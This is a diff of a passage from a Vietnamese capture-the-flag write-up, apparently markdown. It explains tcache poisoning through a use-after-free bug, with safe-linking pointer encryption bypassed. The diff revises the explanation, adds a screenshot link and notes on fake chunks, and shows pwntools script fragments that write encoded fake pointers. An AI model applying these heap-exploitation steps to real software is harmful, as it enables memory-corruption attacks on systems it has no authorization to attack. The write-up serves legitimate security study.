@@ -196,9 +196,9 @@ p.sendlineafter(b'Index:',str(9).encode())
 
 Lúc này đã có 2 chunk trong tcache bins và bug Use-After-Free. Có thể ghi đè lên con trỏ tới chunk sau bằng địa chỉ ta muốn đến.
 
-Khi edit `product[8]` để ghi đè fake chunk phải chú ý đến mã hóa safe-linking. Đồng thời thì ta bắt buộc phải vào `description` nên cần đưa vào fake chunk hợp lệ.
+Khi edit `product[8]` để ghi đè fake chunk phải chú ý đến mã hóa safe-linking. Đồng thời thì ta bắt buộc phải ghi vào bins 0x100 (description) nữa nên đưa vào con trỏ hợp lệ tránh lỗi là tốt nhất.
 
-` Script:
+- Script:
 ```py
 pos=heap_leak+0x7f0
 pos2=heap_leak+0x1380
@@ -213,5 +213,10 @@ p.sendafter(b'description:',p64(xor2))
 p.sendafter(b'manufacturer:',b'B'*0x18)
 ```
 
+<img width="947" height="602" alt="Screenshot 2026-12-17 162140" src="https://github.com/user-attachments/assets/6b65fb14-ec1a-4861-b017-91026f098500" />
+
+Ta đã tiết lập được fake chunk cho tcache bins 0x50 đến nơi ta có thể ghi đè con trỏ `description`.
+
+Và cũng tạo được 1 fake chunk cho bins 0x100 để tránh bị lỗi khi `malloc()`.
 
 
